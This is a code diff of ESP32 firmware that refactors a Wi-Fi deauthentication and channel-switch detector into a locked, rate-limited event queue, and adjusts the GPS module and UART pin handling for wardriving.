+            uint32_t dropped = detector_dropped;
+            detector_dropped = 0;
+            uint32_t limited = detector_csa_rate.capacity_dropped;
+            detector_csa_rate.capacity_dropped = 0;
+            portEXIT_CRITICAL(&detector_event_lock);
+            if (dropped) MY_LOG_INFO(TAG, "Detector event queue overflow: %lu observations dropped", (unsigned long)dropped);
+            if (limited) MY_LOG_INFO(TAG, "Detector CSA rate capacity: %lu observations suppressed", (unsigned long)limited);
+            overflow_last_ms = overflow_now_ms;
+        }
         // Force channel hop if 250ms passed
         int64_t current_time = esp_timer_get_time() / 1000;
-        bool time_expired = (current_time - deauth_detector_last_channel_hop >= sniffer_channel_hop_delay_ms);
+        portENTER_CRITICAL(&detector_event_lock);
+        int hop_delay_ms = detector_trace_hop_delay_locked();
+        portEXIT_CRITICAL(&detector_event_lock);
+        bool time_expired =
+            (current_time - deauth_detector_last_channel_hop >= hop_delay_ms);
         
         if (time_expired) {
             deauth_detector_channel_hop();
@@ -30705,92 +32062,101 @@ static void deauth_detector_task(void *pvParameters) {
     vTaskDelete(NULL);
 }
 
-// Promiscuous callback for deauth_detector - detects deauthentication frames
+// Promiscuous callback: bounded parse/copy only; task owns output and display.
 static void deauth_detector_promiscuous_callback(void *buf, wifi_promiscuous_pkt_type_t type) {
-    if (!deauth_detector_active) {
-        return;
-    }
-    
-    // Filter only MGMT packets (deauth is a management frame)
-    if (type != WIFI_PKT_MGMT) {
-        return;
-    }
-    
-    const wifi_promiscuous_pkt_t *pkt = (wifi_promiscuous_pkt_t *)buf;
+    if (!buf || !deauth_detector_active || type != WIFI_PKT_MGMT) return;
+    portENTER_CRITICAL(&detector_event_lock);
+    bool accepting = detector_accepting;
+    bool defence = detector_defence_requested;
+    uint32_t generation = detector_generation;
+    portEXIT_CRITICAL(&detector_event_lock);
+    if (!accepting) return;
+    const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
+    size_t length;
+    if (!csa_capture_length(pkt->rx_ctrl.sig_len, pkt->rx_ctrl.dump_len, pkt->rx_ctrl.rx_state, &length)) return;
+    if (!length) return;
     const uint8_t *frame = pkt->payload;
-    int len = pkt->rx_ctrl.sig_len;
-    
-    if (len < 24) { // Minimum 802.11 header size
+    detector_event_t event = {0};
+    uint8_t subtype = frame[0] & 0xfcU;
+    if (subtype == 0xc0U) {
+        if (length < DETECTOR_DEAUTH_PREFIX_SIZE) return;
+        memcpy(event.deauth_prefix, frame, DETECTOR_DEAUTH_PREFIX_SIZE);
+        memcpy(event.observation.bssid, frame + 16, 6);
+        event.observation.rssi = pkt->rx_ctrl.rssi;
+        event.legacy_channel = pkt->rx_ctrl.channel;
+        strcpy(event.legacy_ssid, "<Unknown>");
+        event.kind = DETECTOR_EVENT_DEAUTH;
+    } else if (defence &&
+               (subtype == 0xa0U || subtype == 0xb0U ||
+                subtype == 0x00U || subtype == 0x20U)) {
+        size_t minimum = subtype == 0xa0U ? 26U :
+                         subtype == 0xb0U ? 30U :
+                         subtype == 0x00U ? 28U : 34U;
+        if (length < minimum) return;
+        size_t captured = length < DETECTOR_MGMT_PREFIX_SIZE
+                              ? length : DETECTOR_MGMT_PREFIX_SIZE;
+        memcpy(event.management_prefix, frame, captured);
+        event.management_length = (uint8_t)captured;
+        event.rx_us = esp_timer_get_time();
+        memcpy(event.observation.bssid, frame + 16, 6);
+        event.observation.rssi = pkt->rx_ctrl.rssi;
+        event.legacy_channel = pkt->rx_ctrl.channel;
+        event.kind = subtype == 0xa0U ? DETECTOR_EVENT_DISASSOC :
+                     subtype == 0xb0U ? DETECTOR_EVENT_AUTH :
+                     subtype == 0x00U ? DETECTOR_EVENT_ASSOC :
+                                        DETECTOR_EVENT_REASSOC;
+    } else {
+        if (!csa_parse(frame, length, pkt->rx_ctrl.channel, pkt->rx_ctrl.rssi, &event.observation)) return;
+        event.is_csa = true;
+        event.kind = DETECTOR_EVENT_CSA;
+    }
+    event.generation = generation;
+    if (!event.rx_us) event.rx_us = esp_timer_get_time();
+    uint32_t now_ms = event.is_csa ? (uint32_t)(esp_timer_get_time() / 1000) : 0;
+    portENTER_CRITICAL(&detector_event_lock);
+    if (!detector_accepting || detector_generation != generation) {
+        portEXIT_CRITICAL(&detector_event_lock);
         return;
     }
-    
-    // Check if this is a deauthentication frame
-    // Frame Control: Type=0 (Management), Subtype=12 (Deauthentication)
-    // Frame Control byte 0: 0xC0 = (subtype << 4) | (type << 2) = (12 << 4) | (0 << 2) = 0xC0
-    uint8_t frame_type = frame[0] & 0xFC;
-    if (frame_type != 0xC0) {
-        return; // Not a deauthentication frame
+    if (detector_watch_enabled &&
+        !deauth_target_contains(&detector_watch_filter, event.observation.bssid)) {
+        portEXIT_CRITICAL(&detector_event_lock);
+        return;
     }
-    
-    // Extract BSSID (Address 3 in management frames)
-    // 802.11 header: FC(2) + Duration(2) + Addr1(6) + Addr2(6) + Addr3(6) + SeqCtl(2)
-    // Addr3 is at offset 16
-    const uint8_t *bssid_mac = &frame[16];
-    
-    // Get RSSI from rx_ctrl
-    int rssi = pkt->rx_ctrl.rssi;
-    
-    // Lookup SSID by BSSID from scan results
-    const char *ssid = deauth_detector_find_ssid_by_bssid(bssid_mac);
-    const char *ap_name = (ssid && ssid[0] != '\0') ? ssid : "<Unknown>";
-    
-    led_status_notify_event(LED_STATUS_EVENT_THREAT);
-    
-    // Update shared OLED state for task to render
-    snprintf((char *)dd_oled_ssid, sizeof(dd_oled_ssid), "%s", ap_name);
-    snprintf((char *)dd_oled_bssid, sizeof(dd_oled_bssid), "%02X:%02X:%02X:%02X:%02X:%02X",
-             bssid_mac[0], bssid_mac[1], bssid_mac[2], bssid_mac[3], bssid_mac[4], bssid_mac[5]);
-    dd_oled_ch = deauth_detector_current_channel;
-    dd_oled_rssi = rssi;
-    dd_oled_count++;
-    dd_oled_dirty = true;
-    
-    // Print detection: CHANNEL | AP NAME (MAC) | RSSI
-    MY_LOG_INFO(TAG, "[DEAUTH] CH: %d | AP: %s (%02X:%02X:%02X:%02X:%02X:%02X) | RSSI: %d",
-               deauth_detector_current_channel,
-               ap_name,
-               bssid_mac[0], bssid_mac[1], bssid_mac[2], bssid_mac[3], bssid_mac[4], bssid_mac[5],
-               rssi);
-    
+    // Reserve eight entries so a deauth burst cannot starve CSA/Defence control events.
+    if (detector_event_count >= (event.kind == DETECTOR_EVENT_DEAUTH
+                                     ? DETECTOR_DEAUTH_CAPACITY
+                                     : DETECTOR_EVENT_CAPACITY)) {
+        if (detector_dropped != UINT32_MAX) ++detector_dropped;
+        if (detector_dropped_total != UINT32_MAX) ++detector_dropped_total;
+        portEXIT_CRITICAL(&detector_event_lock);
+        return;
+    }
+    if (event.is_csa && !csa_rate_allow(&detector_csa_rate, &event.observation, now_ms)) {
+        portEXIT_CRITICAL(&detector_event_lock);
+        return;
+    }
+    for (size_t i = 0; i < detector_cache_count; ++i) {
+        if (memcmp(detector_cache[i].bssid, event.observation.bssid, 6)) continue;
+        if (event.is_csa) {
+            if (!strcmp(event.observation.ssid, "<Unknown>")) {
+                size_t n = 0;
+                while (n < 32 && detector_cache[i].ssid[n]) ++n;
+                csa_safe_ssid(event.observation.ssid, (const uint8_t *)detector_cache[i].ssid, n);
+            }
+        } else if (detector_cache[i].ssid[0]) {
+            memcpy(event.legacy_ssid, detector_cache[i].ssid, sizeof(event.legacy_ssid));
+        }
+        break;
+    }
+    size_t tail = (detector_event_head + detector_event_count) % DETECTOR_EVENT_CAPACITY;
+    detector_events[tail] = event;
+    ++detector_event_count;
+    portEXIT_CRITICAL(&detector_event_lock);
+    if (defence) deauth_defence_runtime_notify(&detector_defence_runtime);
 }
 
 // === WARDRIVE HELPER FUNCTIONS ===
-
-static const char *gps_get_module_name(gps_module_t module) {
-    switch (module) {
-        case GPS_MODULE_M5STACK_GPS_V11:
-            return "M5StackGPS1.1";
-        case GPS_MODULE_EXTERNAL:
-            return "External";
-        case GPS_MODULE_EXTERNAL_CAP:
-            return "ExternalCap";
-        case GPS_MODULE_ATGM336H:
-        default:
-            return "ATGM336H";
-    }
-}
-
-static bool gps_module_uses_external_feed(gps_module_t module) {
-    return (module == GPS_MODULE_EXTERNAL || module == GPS_MODULE_EXTERNAL_CAP);
-}
-
-static bool gps_module_uses_external_cap_feed(gps_module_t module) {
-    return module == GPS_MODULE_EXTERNAL_CAP;
-}
-
-static const char *gps_external_position_command_name(gps_module_t module) {
-    return gps_module_uses_external_cap_feed(module) ? "set_gps_position_cap" : "set_gps_position";
-}
 
 static void gps_sync_from_selected_external_source(void) {
     if (!gps_module_uses_external_feed(current_gps_module)) {
@@ -30801,20 +32167,6 @@ static void gps_sync_from_selected_external_source(void) {
         current_gps = external_cap_gps_position;
     } else {
         current_gps = external_gps_position;
-    }
-}
-
-static int gps_get_baud_for_module(gps_module_t module) {
-    switch (module) {
-        case GPS_MODULE_M5STACK_GPS_V11:
-            return GPS_BAUD_M5STACK;
-        case GPS_MODULE_EXTERNAL:
-        case GPS_MODULE_EXTERNAL_CAP:
-            // In external mode wardrive does not read GPS UART. Keep safe fallback.
-            return GPS_BAUD_ATGM336H;
-        case GPS_MODULE_ATGM336H:
-        default:
-            return GPS_BAUD_ATGM336H;
     }
 }
 
@@ -30846,7 +32198,9 @@ static esp_err_t init_gps_uart(int baud_rate) {
         return err;
     }
 
-    err = uart_set_pin(GPS_UART_NUM, GPS_TX_PIN, GPS_RX_PIN, UART_PIN_NO_CHANGE, UART_PIN_NO_CHANGE);
+    err = uart_set_pin(GPS_UART_NUM, gps_get_uart_tx_pin(current_gps_module),
+                       gps_get_uart_rx_pin(current_gps_module),
+                       UART_PIN_NO_CHANGE, UART_PIN_NO_CHANGE);
     if (err != ESP_OK) {
         return err;
     }
@@ -30890,7 +32244,7 @@ static void gps_load_state_from_nvs(void) {
     uint8_t module_val = (uint8_t)current_gps_module;
     err = nvs_get_u8(handle, GPS_NVS_KEY_MODULE, &module_val);
     nvs_close(handle);
-    if (err == ESP_OK && module_val <= GPS_MODULE_EXTERNAL_CAP) {
+    if (err == ESP_OK && gps_module_is_valid_persisted(module_val)) {
         current_gps_module = (gps_module_t)module_val;
     }
 }
